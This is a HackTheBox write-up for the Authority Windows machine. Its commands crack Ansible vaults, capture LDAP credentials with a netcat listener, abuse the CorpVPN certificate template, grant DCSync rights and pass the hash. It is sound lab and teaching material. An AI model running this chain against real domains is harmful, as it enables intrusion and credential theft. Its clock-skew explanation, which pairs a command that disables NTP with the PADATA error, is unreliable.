@@ -1,0 +1,343 @@
+---
+title: "Authority"
+description: "HackTheBox Authority: Ansible Vault hashes on the Development share crack to PWM admin credentials, Test LDAP Profile leaks svc_ldap, and the CorpVPN ADCS template plus DACL control enable DCSync for pass-the-hash root."
+date: "2026-12-30"
+difficulty: "Medium"
+published: true
+---
+
+# Authority
+
+[Machine link](https://app.hackthebox.com/machines/Authority)
+
+---
+
+## Machine Information
+
+| | |
+|---|---|
+| **Name** | Authority |
+| **Platform** | Hack The Box |
+| **Difficulty** | Medium |
+| **OS** | Windows |
+| **Release** | 2023-07-15, retired 2023-12-09 |
+| **Target** | 10.129.9.105 |
+| **Domain** | authority.htb |
+| **Attack vector** | SMB guest share enumeration, Ansible Vault cracking with `ansible2john` and hashcat, PWM LDAP coercion, WinRM, AD CS `CorpVPN` abuse, DACL modification, DCSync, pass-the-hash |
+
+## Summary
+
+Authority is a Medium difficulty Windows Active Directory machine. An unauthenticated `Development` SMB share leaks Ansible Vault hashes from a PWM deployment; cracking the shared vault password with hashcat decrypts the PWM admin credentials. Using PWM's "Test LDAP Profile" feature to point LDAP at our listener reveals `svc_ldap`'s plaintext password, giving WinRM access. Because `Domain Computers` can enroll in the vulnerable `CorpVPN` AD CS template, we add a machine account, request a certificate impersonating `administrator`, fix the Kerberos error by syncing clocks, grant `svc_ldap` control of the domain DACL, and DCSync the Administrator's NTLM hash for a pass-the-hash WinRM session.
+
+---
+
+## Enumeration
+
+### Nmap Scan
+
+```bash
+nmap -sC -sV 10.129.9.105
+```
+
+```text
+PORT     STATE SERVICE       VERSION
+53/tcp   open  domain        Simple DNS Plus
+80/tcp   open  http          Microsoft IIS httpd 10.0
+88/tcp   open  kerberos-sec  Microsoft Windows Kerberos
+135/tcp  open  msrpc         Microsoft Windows RPC
+139/tcp  open  netbios-ssn   Microsoft Windows netbios-ssn
+389/tcp  open  ldap          Microsoft Windows Active Directory LDAP (Domain: authority.htb, Site: Default-First-Site-Name)
+445/tcp  open  microsoft-ds?
+464/tcp  open  kpasswd5?
+593/tcp  open  ncacn_http    Microsoft Windows RPC over HTTP 1.0
+636/tcp  open  ssl/ldap      Microsoft Windows Active Directory LDAP (Domain: authority.htb, Site: Default-First-Site-Name)
+3268/tcp open  ldap          Microsoft Windows Active Directory LDAP (Domain: authority.htb, Site: Default-First-Site-Name)
+3269/tcp open  ssl/ldap      Microsoft Windows Active Directory LDAP (Domain: authority.htb, Site: Default-First-Site-Name)
+5985/tcp open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+Service Info: Host: AUTHORITY; OS: Windows
+```
+
+```bash
+echo "10.129.9.105 authority.htb authority.htb.corp" | sudo tee -a /etc/hosts
+```
+
+### Task 1
+
+**What is the name of the web-based service running on TCP 8443?**
+
+The login page on port 8443 exposes Configuration Manager and Configuration Editor links:
+
+![The PWM sign-in page on port 8443](/images/writeups/hackthebox/authority-pwm-login.png)
+
+**Answer:** `PWM`
+
+### Task 2
+
+**What is the name of the SMB share that allows READ access to unauthenticated users?**
+
+```bash
+crackmapexec smb authority.htb -u 'hello' -p '' --shares
+```
+
+```text
+SMB  authority.htb  445  AUTHORITY  Share           Permissions  Remark
+SMB  authority.htb  445  AUTHORITY  -----           -----------  ------
+SMB  authority.htb  445  AUTHORITY  Department Shares
+SMB  authority.htb  445  AUTHORITY  Development     READ
+SMB  authority.htb  445  AUTHORITY  IPC$            READ         Remote IPC
+SMB  authority.htb  445  AUTHORITY  NETLOGON                     Logon server share
+SMB  authority.htb  445  AUTHORITY  SYSVOL                       Logon server share
+```
+
+**Answer:** `Development`
+
+### Task 3
+
+**What is the value of the pwn_admin_password?**
+
+Log in to the `Development` share and download the `Automation` tree with `recurse ON`, `prompt OFF` and `mget *`. Under `PWM/defaults/main.yml` we find Ansible Vault hashes for `pwm_admin_login`, `pwm_admin_password` and `ldap_admin_password` (vault ciphertext redacted here):
+
+![PWM/defaults/main.yml with three !vault blocks](/images/writeups/hackthebox/authority-vaults.png)
+
+Strip the leading whitespace with `sed` before converting with `ansible2john.py`:
+
+```bash
+sed -i 's/^[ \t]*//' hashes
+ansible2john vault1 vault2 vault3 > vault_hashes
+```
+
+```text
+vault1:$ansible$0*0*2fe48d56…[truncated]
+vault2:$ansible$0*0*15c849c2…[truncated]
+vault3:$ansible$0*0*c0810540…[truncated]
+```
+
+All three vaults share the same password, cracked with hashcat in autodetect mode:
+
+```bash
+hashcat -a 0 --username vault_hashes /usr/share/wordlists/rockyou.txt
+```
+
+```text
+$ansible$0*0*15c849c2…[truncated]:!@#…^&*
+$ansible$0*0*2fe48d56…[truncated]:!@#…^&*
+$ansible$0*0*c0810540…[truncated]:!@#…^&*
+```
+
+Install `ansible-vault` in a virtual environment and decrypt each file with the cracked password:
+
+```console
+cat vault1 | ansible-vault decrypt
+Decryption successful
+svc_pwm
+cat vault2 | ansible-vault decrypt
+Decryption successful
+pWm_…_!23
+cat vault3 | ansible-vault decrypt
+Decryption successful
+DevT…@123
+```
+
+**Password:** `!@#…^&*`
+
+**Answer:** `pWm_…_!23`
+
+### Task 4
+
+**Inside the PWM configuration editor, on one of the pages there's a way to get Authority to try to authenticate to our server using LDAP. What is the text on the button (ignoring any emoji) that initiates that connection?**
+
+**Login:** `svc_pwm`:`pWm_…_!23`
+
+![PWM Configuration Manager authentication screen](/images/writeups/hackthebox/authority-pwm-config-auth.png)
+
+**Answer:** `Test LDAP Profile`
+
+### Task 5
+
+**What is the svc_ldap user's password?**
+
+Replace the LDAP URL (remove the `s` so `ldaps` becomes `ldap`) with your own IP and port while a Netcat listener is active:
+
+![PWM LDAP connection settings with the Test LDAP Profile button](/images/writeups/hackthebox/authority-test-ldap.png)
+
+```bash
+nc -lvnp 389
+```
+
+```text
+listening on [any] 389 ...
+connect to [10.10.15.70] from (UNKNOWN) [10.129.9.105] 62472
+0Y`T;CN=svc_ldap,OU=Service Accounts,OU=CORP,DC=authority,DC=htblDaP_…le4r!
+```
+
+**Answer:** `lDaP…le4r!`
+
+### Task 6: User Flag
+
+**Submit the flag located on the svc_ldap user's desktop.**
+
+Log in through Evil-WinRM using the newly found credentials:
+
+```bash
+evil-winrm -i authority.htb -u svc_ldap -p 'lDaP…le4r!'
+```
+
+```console
+*Evil-WinRM* PS C:\Users\svc_ldap\Desktop> type user.txt
+b61c…a685
+```
+
+---
+
+## Privilege Escalation
+
+### Task 7
+
+**What is the name of the vulnerable template in ADCS on Authority?**
+
+Use `certipy`, installed from `https://github.com/ly4k/Certipy/wiki/04-%E2%80%90-Installation`, to enumerate AD CS:
+
+```bash
+certipy find -u svc_ldap -p 'lDaP…le4r!' -target authority.htb -text -stdout -vulnerable
+```
+
+```text
+[*] Found 37 certificate templates
+[*] Found 1 certificate authority
+[*] Found 13 enabled certificate templates
+Certificate Templates
+  0
+    Template Name                       : CorpVPN
+    Display Name                        : Corp VPN
+    Certificate Authorities             : AUTHORITY-CA
+```
+
+Certipy prints a DNS resolution warning for `authority.htb` but still enumerates the templates over LDAP.
+
+**Answer:** `CorpVPN`
+
+### Task 8
+
+**What group (in the format given in the certipy output) has dangerous access to the CorpVPN template?**
+
+```text
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : AUTHORITY.HTB\Domain Computers
+```
+
+**Answer:** `AUTHORITY.HTB\Domain Computers`
+
+### Task 9
+
+**When trying to authenticate as the administrator user using a .pfx file generated by certipy, what error comes back from the DC?**
+
+Add a computer account with `addcomputer.py`, then request a certificate for `administrator@authority.htb` with `certipy req`:
+
+```bash
+addcomputer.py 'authority.htb/svc_ldap:lDaP…le4r!' -method LDAPS -computer-name wed -computer-pass 'pass…ord' -dc-ip 10.129.9.105
+```
+
+```text
+[*] Successfully added machine account wed$ with password pass…ord.
+```
+
+```bash
+certipy req -username 'wed$' -password 'pass…ord' -ca AUTHORITY-CA -dc-ip 10.129.9.105 -template CorpVPN -upn administrator@authority.htb -dns authority.htb -debug
+```
+
+```text
+[*] Successfully requested certificate
+[*] Got certificate with multiple identities
+    UPN: 'administrator@authority.htb'
+    DNS Host Name: 'authority.htb'
+[*] Wrote certificate and private key to 'administrator_authority.pfx'
+```
+
+Authenticating with the PFX selects the UPN identity and fails with a Kerberos error:
+
+```bash
+certipy auth -pfx administrator_authority.pfx -dc-ip 10.129.9.105 -domain authority.htb
+```
+
+```text
+[*] Found multiple identities in certificate
+[*] Please select an identity:
+    [0] UPN: 'administrator@authority.htb' (administrator@authority.htb)
+    [1] DNS Host Name: 'authority.htb' (authority$@htb)
+> 0
+[*] Using principal: 'administrator@authority.htb'
+[*] Trying to get TGT...
+[-] Got error while trying to request TGT: Kerberos SessionError: KDC_ERR_PADATA_TYPE_NOSUPP(KDC has no support for padata type)
+```
+
+**Answer:** `KDC_ERR_PADATA_TYPE_NOSUPP`
+
+### Task 10
+
+**What is the administrator user's NTLM hash?**
+
+To fix the error, sync the clocks:
+
+```bash
+sudo timedatectl set-ntp false
+certipy auth -pfx administrator_authority.pfx -dc-ip 10.129.9.105 -domain authority.htb
+```
+
+The PFX then authenticates to LDAPS as `HTB\Administrator`. Using Certipy's LDAP shell, grant `svc_ldap` control of the domain DACL so it can DCSync:
+
+```bash
+certipy auth -pfx administrator_authority.pfx -dc-ip 10.129.9.105 -domain authority.htb -ldap-shell
+```
+
+```console
+[*] Authenticated to '10.129.9.105' as: 'u:HTB\\Administrator'
+# grant_control (objectClass=domain) svc_ldap
+Resolved 'svc_ldap' to 'S-1-5-21-622327497-3269355298-2248959698-1601'
+Resolved '(objectClass=domain)' to 'DC=authority,DC=htb'
+DACL modified successfully!
+'svc_ldap' now has control of 'DC=authority,DC=htb'
+# exit
+```
+
+Dump the Administrator hash with `impacket-secretsdump`:
+
+```bash
+impacket-secretsdump 'authority.htb/svc_ldap:lDaP…le4r!@10.129.9.105' -just-dc-user administrator
+```
+
+```text
+[*] Using the DRSUAPI method to get NTDS.DIT secrets
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:6961…a4ed:::
+```
+
+**Answer:** `6961…a4ed`
+
+### Root Flag
+
+Passing the hash as a password fails with `WinRM::WinRMAuthorizationError`, so authenticate with `-H`:
+
+```bash
+evil-winrm -i authority.htb -u Administrator -H 6961…a4ed
+```
+
+```console
+*Evil-WinRM* PS C:\Users\Administrator\Desktop> type root.txt
+541d…0043
+```
+
+<div className="max-w-[420px] mx-auto">
+
+![You have solved Authority](/images/writeups/hackthebox/authority-solved.png)
+
+</div>
+
+---
+
+## Lessons Learned
+
+- **Development shares leak deployment secrets.** The unauthenticated `Development` share contained Ansible Vault hashes for the PWM deployment, all protected by one weak shared password.
+- **PWM can be turned into an LDAP client.** "Test LDAP Profile" sent an LDAP bind to our listener, revealing `svc_ldap`'s plaintext password with no cracking needed.
+- **Machine accounts can enroll in user-like templates.** `AUTHORITY.HTB\Domain Computers` had enrollment rights on `CorpVPN`, so adding a computer account allowed a certificate with an arbitrary Administrator UPN.
+- **Clock skew breaks Kerberos certificate auth.** Disabling NTP resolved `KDC_ERR_PADATA_TYPE_NOSUPP` and let Certipy authenticate over LDAPS.
+- **DACL control turns into DCSync.** Granting `svc_ldap` control of the domain gave replication rights, and the Administrator NT hash worked directly as a pass-the-hash WinRM credential.
